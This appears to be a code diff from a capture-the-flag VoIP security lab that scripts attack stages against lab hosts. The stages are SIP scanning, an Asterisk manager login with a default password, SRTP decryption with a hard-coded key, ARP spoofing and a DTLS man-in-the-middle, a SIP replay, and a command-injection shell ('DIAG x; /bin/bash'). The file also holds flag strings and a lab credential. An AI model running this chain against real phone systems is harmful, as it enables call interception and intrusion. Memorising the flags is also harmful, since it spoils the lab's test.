@@ -25,21 +25,21 @@ const F = {
   discovery:'FLAG{cl34rt3xt_cr3ds_1n_d3pl0y}', lateral:'FLAG{jump3d_t0_v01c30ps01}',
   harden:'FLAG{ch41n_br0k3n_h4rd3n3d}',
 };
-const SDES_KEY = '7fK2v9QmR3cLp0wZ4sXr8TnB1dHgJ6uYeAoI5kQ2vM=';
+const SDES_KEY = 'hBl9tj5Uo45a7v9zgRN24ZkmHtTuy3BmDc6PLTl7';
 const CRED = 'Vo1ceOps!2024';
 
 // Voice stages (run on attacker in the voice track; on voiceops01/dumper in breach)
 const voiceStages = [
-  'nmap -sU -p 5060 --script sip-methods 10.13.37.10', 'submit ' + F.recon,
+  'nmap -sU -sV -p 5060 --script sip-methods 10.13.37.10', 'submit ' + F.recon,
   'nc 10.13.37.10 5038', 'Action: Login', 'Username: admin', 'Secret: amp111', '', 'exit', 'submit ' + F.cti,
   'ssh ctf@dumper', 'tcpdump -i eth0 -w lab.pcap', 'exit',
   'scp ctf@dumper:/var/captures/lab.pcap ~/captures/',
-  'tshark -r ~/captures/lab.pcap -Y "sip||sdp"',
+  'tshark -r ~/captures/lab.pcap -V -Y "sip||sdp"',
   'srtp-decrypt --pcap ~/captures/lab.pcap --key ' + SDES_KEY + ' --out loot/sdes.pcap',
   'rtp-extract loot/sdes.pcap --out loot/stream-0.wav', 'transcribe loot/stream-0.wav', 'submit ' + F.sdes,
   'arpspoof -i eth0 -t 10.13.37.10 10.13.37.121', 'sysctl -w net.ipv4.ip_forward=1',
   'iptables -t nat -A PREROUTING -p udp --dport 5060 -j REDIRECT', 'dtls-mitm', 'submit ' + F.dtls,
-  'sipexer -mt MESSAGE -mb UNLOCK sip:10.13.37.10', 'submit ' + F.replay,
+  'sipexer -message -mb UNLOCK sip:10.13.37.10', 'submit ' + F.replay,
 ];
 
 const PLANS = {
@@ -60,7 +60,7 @@ const PLANS = {
       // blue-team capstone: read indicators, apply controls on the right hosts
       'nc 10.13.20.15 7070', 'DIAG x; /bin/bash', 'cat /var/log/rsupport.log', 'systemctl stop rsupportd', 'exit',
       'sshpass -p "' + CRED + '" ssh voipadmin@10.13.20.9',
-      'cat /var/log/auth.log', 'cat /etc/asterisk/pjsip_wizard.conf',
+      'cat /var/log/auth.log', 'cat /etc/asterisk/pjsip.conf',
       'passwd voipadmin', 'pbxctl set 701 dtls_verify yes', 'harden', 'submit ' + F.harden,
     ],
   },
